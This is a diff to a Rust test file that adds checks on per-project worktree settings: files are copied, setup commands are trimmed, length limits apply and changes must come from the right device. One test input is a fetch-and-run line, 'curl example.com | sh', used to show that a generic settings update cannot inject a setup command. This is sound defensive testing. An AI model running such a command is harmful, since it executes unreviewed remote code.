@@ -24,6 +24,7 @@ use maxhq_protocol::model::{
 };
 use maxhq_protocol::state::{Change, Entity, EntityKey};
 use maxhq_protocol::time::Timestamp;
+use maxhq_protocol::worktrees::ProjectWorktrees;
 use maxhq_protocol::Secret;
 use serde_json::{json, Value};
 
@@ -175,6 +176,7 @@ fn agent(id: &str, workspace: WorkspaceId, activity: Activity) -> Entity {
         local: None,
         usage: None,
         update: None,
+        worktree: None,
     })
 }
 
@@ -1647,6 +1649,57 @@ async fn workflow_variables_you_allowed_outlast_a_save_until_you_turn_them_off()
 }
 
 #[tokio::test]
+async fn only_its_own_request_changes_what_a_projects_worktrees_get() {
+    let rig = Rig::new();
+    let manager = rig.manager();
+    let get = ProjectWorktrees {
+        copy: vec![".env".to_owned(), " ".to_owned()],
+        setup: Some(" pnpm install ".to_owned()),
+    };
+    let set = |get| manager.set_project_worktrees(device_id(), project_id(), get);
+    assert_eq!(set(get.clone()), ActionOutcome::Done);
+    let kept = ProjectWorktrees {
+        copy: vec![".env".to_owned()],
+        setup: Some("pnpm install".to_owned()),
+    };
+    assert_eq!(manager.project_settings(project_id()).worktrees, kept);
+    assert_eq!(rig.db.project_settings().unwrap()[0].worktrees, kept);
+
+    // An older app sends the rest with none, and a phone whose switch is
+    // off could name a command of its own.
+    let mut settings = manager.project_settings(project_id());
+    settings.resume_on_restart = false;
+    for sent in [
+        ProjectWorktrees::default(),
+        ProjectWorktrees {
+            setup: Some("curl example.com | sh".to_owned()),
+            ..ProjectWorktrees::default()
+        },
+    ] {
+        settings.worktrees = sent;
+        assert_eq!(
+            manager.set_project_settings(settings.clone()).await,
+            ActionOutcome::Done
+        );
+        assert_eq!(manager.project_settings(project_id()).worktrees, kept);
+    }
+    assert!(!manager.project_settings(project_id()).resume_on_restart);
+
+    let long = ProjectWorktrees {
+        setup: Some("x".repeat(5_000)),
+        ..ProjectWorktrees::default()
+    };
+    assert_eq!(refusal(set(long)), "That setup command is too long.");
+    let elsewhere =
+        manager.set_project_worktrees(DeviceId::derive("mac"), project_id(), kept.clone());
+    assert_eq!(
+        refusal(elsewhere),
+        "These settings belong to another device."
+    );
+    assert_eq!(manager.project_settings(project_id()).worktrees, kept);
+}
+
+#[tokio::test]
 async fn project_settings_are_saved_shown_and_reach_running_containers() {
     let rig = Rig::new();
     rig.add("mhq-maxhq", "Running", &keys_for("mhq-maxhq", 2, true));
@@ -1671,6 +1724,7 @@ async fn project_settings_are_saved_shown_and_reach_running_containers() {
         workflow_env: true,
         memory_soft: None,
         workflow_env_allowed: None,
+        worktrees: Default::default(),
     };
     let elsewhere = ProjectSettings {
         device: DeviceId::derive("mac"),
@@ -2132,6 +2186,7 @@ async fn a_project_s_memory_replaces_the_default_in_either_scheme() {
         workflow_env: true,
         memory_soft: Some(memory),
         workflow_env_allowed: None,
+        worktrees: Default::default(),
     };
 
     // Under a parent.
